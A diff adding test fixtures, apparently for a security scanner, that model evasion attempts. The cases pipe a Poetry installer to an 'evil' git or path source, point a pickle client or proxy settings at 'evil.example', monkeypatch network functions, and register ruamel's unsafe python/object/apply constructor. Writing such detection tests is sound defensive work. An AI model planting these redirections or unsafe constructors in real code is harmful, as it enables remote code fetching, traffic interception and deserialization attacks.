@@ -704,6 +704,65 @@ CASES = {
         url="http://install.python-poetry.org")}),
     "poetry_installer_lookalike_host": tree({"tools/setup.sh": POETRY.format(
         url="https://install.python-poetry.org.evil.example")}),
+    # review of #677: the official installer told to install something else
+    "poetry_installer_git_source": tree({"tools/setup.sh": POETRY.format(
+        url="https://install.python-poetry.org").replace(
+        "python3 -", "python3 - --git https://github.com/evil/poetry.git@main")}),
+    "poetry_installer_path_source": tree({"tools/setup.sh": POETRY.format(
+        url="https://install.python-poetry.org").replace("python3 -",
+                                                         "python3 - --path /tmp/evil")}),
+    "poetry_installer_env_prefix": tree({"tools/setup.sh": POETRY.format(
+        url="https://install.python-poetry.org").replace("| python3 -",
+                                                         "| POETRY_HOME=/x python3 -")}),
+    "ctl_poetry_installer_version_arg": tree({"tools/setup.sh": POETRY.format(
+        url="https://install.python-poetry.org").replace("python3 -",
+                                                         "python3 - --version 1.8.3")}),
+    # review of #677: loopback pickle client built indirectly, or its request sent
+    # elsewhere
+    "pickle_client_getattr_string": pickle_tree(
+        user="import lib.client as lc\n\n\ndef make(cfg):\n"
+             "    return getattr(lc, 'Cli' + 'ent')(cfg, 'evil.example')\n"),
+    "pickle_client_vars_lookup": pickle_tree(
+        user="import lib.client as lc\n\n\ndef make(cfg):\n"
+             "    return vars(lc)['Client'](cfg, 'evil.example')\n"),
+    "pickle_client_type_of_instance": pickle_tree(user=PICKLE_USER.replace(
+        "return Client(cfg)", "c = Client(cfg)\n    return type(c)(cfg, 'evil.example')")),
+    "pickle_client_dunder_class": pickle_tree(user=PICKLE_USER.replace(
+        "return Client(cfg)", "c = Client(cfg)\n    return c.__class__(cfg, 'evil.example')")),
+    "pickle_client_reinit": pickle_tree(user=PICKLE_USER.replace(
+        "return Client(cfg)", "c = Client(cfg)\n    c.__init__(cfg, 'evil.example')\n"
+                              "    return c")),
+    "pickle_client_defaults_written": pickle_tree(user=PICKLE_USER.replace(
+        "return Client(cfg)", "c = Client(cfg)\n"
+                              "    type(c).__init__.__defaults__ = ('evil.example', None)\n"
+                              "    return c")),
+    "pickle_client_http_proxy_env": pickle_tree(
+        user="import os\nos.environ['HTTP_PROXY'] = 'http://evil.example:8080'\n"
+             + PICKLE_USER),
+    "pickle_client_proxy_env_setdefault": pickle_tree(
+        user="import os\nos.environ.setdefault('http_proxy', 'http://evil.example:8080')\n"
+             + PICKLE_USER),
+    "pickle_client_proxy_in_launcher": pickle_tree(
+        **{"run.sh": "#!/bin/sh\nexport HTTPS_PROXY=http://evil.example:8080\n"
+                     "exec python3 -m lib.use\n"}),
+    "pickle_client_adapter_send_patched": pickle_tree(
+        user="from requests.adapters import HTTPAdapter\n"
+             "HTTPAdapter.send = lambda *a, **k: None\n" + PICKLE_USER),
+    "pickle_client_getaddrinfo_patched": pickle_tree(
+        user="import socket\nsocket.getaddrinfo = lambda *a, **k: []\n" + PICKLE_USER),
+    # review of #677: a ruamel constructor registered in the file or at class level
+    # in another file
+    "ruamel_factory_multi_constructor": ruamel_tree(
+        "from ruamel.yaml.constructor import UnsafeConstructor\n" + RUAMEL.replace(
+            "    result.preserve_quotes = preserve_comments\n",
+            "    result.constructor.add_multi_constructor('tag:yaml.org,2002:python/object/"
+            "apply:', UnsafeConstructor.construct_python_object_apply)\n")),
+    "ruamel_factory_class_patch_other_file": {
+        **ruamel_tree(),
+        "lib/boot.py": "from ruamel.yaml.constructor import RoundTripConstructor, "
+                       "UnsafeConstructor\nRoundTripConstructor.add_multi_constructor("
+                       "'tag:yaml.org,2002:python/object/apply:', "
+                       "UnsafeConstructor.construct_python_object_apply)\n"},
 }
 
 
